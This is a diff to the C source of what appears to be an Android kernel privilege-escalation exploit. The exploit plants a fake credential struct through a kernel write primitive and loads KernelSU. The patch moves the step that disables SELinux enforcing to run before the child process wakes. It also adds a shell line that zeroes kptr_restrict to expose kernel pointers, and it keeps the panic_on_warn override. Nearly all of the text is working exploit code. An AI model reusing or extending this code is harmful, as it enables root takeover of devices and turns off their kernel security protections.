@@ -3257,6 +3257,11 @@ int timer_ksu_stage_write(const char *ksu_kmi)
         "echo \"$KSUD\" > /data/local/tmp/ksud_path 2>/dev/null\n"
         "KSUVER=$(\"$KSUD\" --version 2>&1 | head -n1)\n"
         "echo \"[ksu] manager=$PKG ksud=$KSUD version=$KSUVER\"\n"
+        /* ksud resolves unexported imports through /proc/kallsyms, and
+         * kptr_restrict=2 zeroes those pointers even for root. */
+        "echo 0 > /proc/sys/kernel/kptr_restrict 2>/dev/null\n"
+        "echo \"[ksu] kptr_restrict=$(cat /proc/sys/kernel/kptr_restrict "
+        "2>/dev/null)\"\n"
         /* ksud >= 3.3.0 daemonizes *before* it loads anything: the parent
          * _exit(0)s in create_daemon_impl() and the real work runs in a
          * detached grandchild whose stdout/stderr are already /dev/null.
@@ -7742,7 +7747,7 @@ int main(int argc, char **argv)
     {
         struct plant_res fc;
         struct child_report crep;
-        int landed = 0;
+        int landed = 0, selinux_off = 0;
 
         if (!g_child_task)
             park_forever("child task not leaked");
@@ -7813,6 +7818,20 @@ int main(int argc, char **argv)
                 logf("[!] fake_cred plant %d missed; retrying\n", a);
                 continue;
             }
+            /*
+             * The fake cred carries the kernel SELinux SID, so the child
+             * cannot use its inherited shell-created pipes while enforcing
+             * and would exit 134 before it can report the probe.  Clear
+             * SELinux enforcing before waking the child, as the old
+             * post-plant endgame did before the child resumed.
+             */
+            if (!selinux_off)
+            {
+                if (stage_write(SELINUX_STATE_STATIC + g_slide - 7, 0,
+                                "selinux", raw, NULL))
+                    park_forever("selinux write failed");
+                selinux_off = 1;
+            }
             logf("[+] fake cred A=%#llx selinux_state=%#llx\n", fc.A,
                  SELINUX_STATE_STATIC + g_slide);
             if (send_go_msg(go_fd, 'P') ||
@@ -7873,9 +7892,6 @@ int main(int argc, char **argv)
         }
         if (crep.uid != 0 || crep.euid != 0)
             park_forever("fake uid fix failed");
-        if (stage_write(SELINUX_STATE_STATIC + g_slide - 7, 0,
-                        "selinux", raw, NULL))
-            park_forever("selinux write failed");
         if (read_panic_on_warn() != 0 &&
             stage_write(PANIC_ON_WARN_STATIC + g_slide, 0,
                         "panic_on_warn", raw, NULL))
